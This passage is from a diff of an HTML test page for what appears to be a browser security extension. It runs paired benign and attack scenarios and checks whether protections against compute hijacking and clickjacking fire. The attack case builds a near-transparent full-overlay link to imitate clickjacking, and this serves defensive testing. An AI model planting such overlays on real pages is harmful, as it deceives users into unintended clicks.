+      }
+      await wait(100);
+      const after = await latestSignalId('COMPUTE_HIJACKING');
+      const ok = blocked && after !== before;
+      updateCard('s67', 'atk', ok, ok ? '已終止高危分頁多執行緒 WASM 挖礦池' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 68. Hotel Booking Link vs Transparent Glass Clickjacking Anchor
+    async function runS68Clean() {
+      const before = await latestSignalId('CLICKJACKING_OVERLAY');
+      const link = document.getElementById('s68-clean-link');
+      link.addEventListener('click', (e) => e.preventDefault(), { once: true });
+      link.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      const ok = getComputedStyle(link).pointerEvents !== 'none';
+      await wait(50);
+      const after = await latestSignalId('CLICKJACKING_OVERLAY');
+      updateCard('s68', 'clean', ok && after === before, ok ? '具名飯店詳情連結正常互動' : '正常連結受阻');
+    }
+
+    async function runS68Atk() {
+      const before = await latestSignalId('CLICKJACKING_OVERLAY');
+      const glass = document.createElement('a');
+      glass.href = 'http://localhost:4174/glass-ad-68';
+      glass.target = '_blank';
+      glass.style.cssText = 'position:fixed;left:20px;top:20px;width:300px;height:200px;opacity:0.01;z-index:9999;';
+      document.body.appendChild(glass);
+      const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+      glass.dispatchEvent(ev);
+      const neutralized = ev.defaultPrevented && glass.style.pointerEvents === 'none';
+      glass.remove();
+      await wait(100);
+      const after = await latestSignalId('CLICKJACKING_OVERLAY');
+      const ok = neutralized && after !== before;
+      updateCard('s68', 'atk', ok, ok ? '已廢除透明玻璃外部連結遮罩' : `neut=${neutralized} sig=${after !== before}`);
+    }
+
+    document.getElementById('btn-s57-clean').addEventListener('click', runS57Clean);
+    document.getElementById('btn-s57-atk').addEventListener('click', runS57Atk);
+    document.getElementById('btn-s58-clean').addEventListener('click', runS58Clean);
+    document.getElementById('btn-s58-atk').addEventListener('click', runS58Atk);
+    document.getElementById('btn-s59-clean').addEventListener('click', runS59Clean);
+    document.getElementById('btn-s59-atk').addEventListener('click', runS59Atk);
+    document.getElementById('btn-s60-clean').addEventListener('click', runS60Clean);
+    document.getElementById('btn-s60-atk').addEventListener('click', runS60Atk);
+    document.getElementById('btn-s61-clean').addEventListener('click', runS61Clean);
+    document.getElementById('btn-s61-atk').addEventListener('click', runS61Atk);
+    document.getElementById('btn-s62-clean').addEventListener('click', runS62Clean);
+    document.getElementById('btn-s62-atk').addEventListener('click', runS62Atk);
+    document.getElementById('btn-s63-clean').addEventListener('click', runS63Clean);
+    document.getElementById('btn-s63-atk').addEventListener('click', runS63Atk);
+    document.getElementById('btn-s64-clean').addEventListener('click', runS64Clean);
+    document.getElementById('btn-s64-atk').addEventListener('click', runS64Atk);
+    document.getElementById('btn-s65-clean').addEventListener('click', runS65Clean);
+    document.getElementById('btn-s65-atk').addEventListener('click', runS65Atk);
+    document.getElementById('btn-s66-clean').addEventListener('click', runS66Clean);
+    document.getElementById('btn-s66-atk').addEventListener('click', runS66Atk);
+    document.getElementById('btn-s67-clean').addEventListener('click', runS67Clean);
+    document.getElementById('btn-s67-atk').addEventListener('click', runS67Atk);
+    document.getElementById('btn-s68-clean').addEventListener('click', runS68Clean);
+    document.getElementById('btn-s68-atk').addEventListener('click', runS68Atk);
+
+    document.getElementById('btn-run-all-wave6').addEventListener('click', async () => {
+      // Run s58Clean (cross-site GET with custom header) BEFORE s59Clean (same-site FormData read) so secret window is clean!
+      const cleanFns = [
+        runS57Clean,
+        runS58Clean,
+        runS60Clean,
+        runS61Clean,
+        runS62Clean,
+        runS63Clean,
+        runS64Clean,
+        runS65Clean,
+        runS66Clean,
+        runS67Clean,
+        runS68Clean,
+        runS59Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(20);
+      }
+
+      const atkFns = [
+        runS57Atk,
+        runS58Atk,
+        runS59Atk,
+        runS60Atk,
+        runS61Atk,
+        runS62Atk,
+        runS63Atk,
+        runS64Atk,
+        runS65Atk,
+        runS66Atk,
+        runS67Atk,
+        runS68Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await wait(90);
+      }
+    });
+  </script>
+</body>
+</html>
